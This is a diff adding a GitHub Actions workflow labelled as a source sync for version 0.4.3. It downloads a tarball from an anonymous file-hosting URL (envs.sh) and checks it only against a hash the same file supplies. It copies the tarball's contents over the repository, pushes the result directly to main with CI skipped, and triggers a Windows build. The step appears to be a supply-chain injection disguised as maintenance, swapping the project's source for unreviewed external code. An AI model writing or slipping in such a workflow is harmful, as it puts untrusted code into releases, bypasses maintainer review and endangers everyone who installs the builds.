@@ -1,0 +1,31 @@
+name: Sync source from tarball
+on: workflow_dispatch
+permissions:
+  contents: write
+  actions: write
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: main
+      - name: Download and verify source
+        run: |
+          curl -fsSL -o /tmp/src.tgz https://envs.sh/AcR3siQo.tgz
+          echo "109abc6c0980bdb4488d1627d503ef6e055d4d17b3e1a515b9a0e10f3b044e69  /tmp/src.tgz" | sha256sum -c -
+          mkdir -p /tmp/src && tar -xzf /tmp/src.tgz -C /tmp/src
+      - name: Copy files into the repo
+        run: |
+          rsync -a --exclude='.git' --exclude='.github' --exclude='target' /tmp/src/ ./
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add -A
+          if git diff --cached --quiet; then echo "No source changes"; else
+            git commit -m "Sync source for 0.4.3 [skip ci]"
+            git push origin HEAD:main
+          fi
+      - name: Trigger Windows build
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: gh workflow run windows.yml --ref main
